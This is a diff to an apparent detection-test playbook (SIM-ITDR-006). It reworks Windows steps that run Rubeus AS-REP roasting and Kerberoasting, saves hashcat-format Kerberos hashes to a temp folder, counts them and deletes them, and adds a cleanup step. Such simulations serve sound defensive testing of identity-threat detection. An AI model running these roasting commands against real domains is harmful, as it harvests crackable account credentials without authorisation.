@@ -81,7 +81,15 @@ echo '[*] ITDR should flag an AS-REQ/4768 for a pre-auth-disabled account'
 **windows**
 
 ```bash
-Rubeus.exe asreproast /user:helpdesk-admin /format:hashcat /outfile:C:\Windows\Temp\asrep.txt
+$d = Join-Path $env:TEMP 'cortexsim-itdr006'
+New-Item -ItemType Directory -Force -Path $d | Out-Null
+$out = Join-Path $d 'asrep.txt'
+Rubeus.exe asreproast /user:helpdesk-admin /format:hashcat "/outfile:$out"
+$rc = $LASTEXITCODE
+$n = if (Test-Path -LiteralPath $out) { @(Get-Content -LiteralPath $out).Count } else { 0 }
+Remove-Item -Recurse -Force $d
+if ($rc -ne 0) { Write-Error "Rubeus asreproast exited $rc"; exit $rc }
+Write-Output "cortexsim-itdr006-asrep-roast hashes=$n (file deleted in-step)"
 ```
 
 </details>
@@ -109,7 +117,15 @@ echo '[*] ITDR should flag a 4769 TGS-REQ RC4 burst for >=3 distinct SPNs from o
 **windows**
 
 ```bash
-Rubeus.exe kerberoast /rc4opsec /outfile:C:\Windows\Temp\tgs.txt
+$d = Join-Path $env:TEMP 'cortexsim-itdr006'
+New-Item -ItemType Directory -Force -Path $d | Out-Null
+$out = Join-Path $d 'tgs.txt'
+Rubeus.exe kerberoast /rc4opsec "/outfile:$out"
+$rc = $LASTEXITCODE
+$n = if (Test-Path -LiteralPath $out) { @(Get-Content -LiteralPath $out).Count } else { 0 }
+Remove-Item -Recurse -Force $d
+if ($rc -ne 0) { Write-Error "Rubeus kerberoast exited $rc"; exit $rc }
+Write-Output "cortexsim-itdr006-kerberoast hashes=$n (file deleted in-step)"
 ```
 
 </details>
@@ -136,6 +152,7 @@ Rubeus.exe kerberoast /rc4opsec /outfile:C:\Windows\Temp\tgs.txt
 
 ```bash
 rm -f /tmp/cortexsim_itdr006_users.txt /tmp/cortexsim_itdr006_asrep.txt /tmp/cortexsim_itdr006_tgs.txt
+cmd.exe /c if exist "%TEMP%\cortexsim-itdr006" rd /s /q "%TEMP%\cortexsim-itdr006"
 echo '[CortexSim] SIM-ITDR-006 cleanup complete'
 ```
 
